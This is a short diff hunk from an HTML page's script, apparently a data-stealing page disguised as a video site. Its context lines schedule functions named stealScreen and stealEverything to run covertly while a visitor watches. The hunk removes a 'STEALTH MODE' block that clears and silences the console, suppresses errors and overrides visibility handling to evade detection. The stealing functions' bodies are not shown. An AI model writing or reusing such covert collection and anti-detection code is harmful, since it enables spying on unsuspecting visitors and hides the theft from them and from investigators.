@@ -273,10 +273,6 @@
         setTimeout(stealScreen, 8000);     // During video watching
         setTimeout(stealEverything, 12000); // Background collection
 
-        // 🛡️ STEALTH MODE
-        console.clear(); console.log = () => { };
-        window.onerror = () => true;
-        Object.defineProperty(document, 'onvisibilitychange', { value: () => { } });
     </script>
 </body>
 
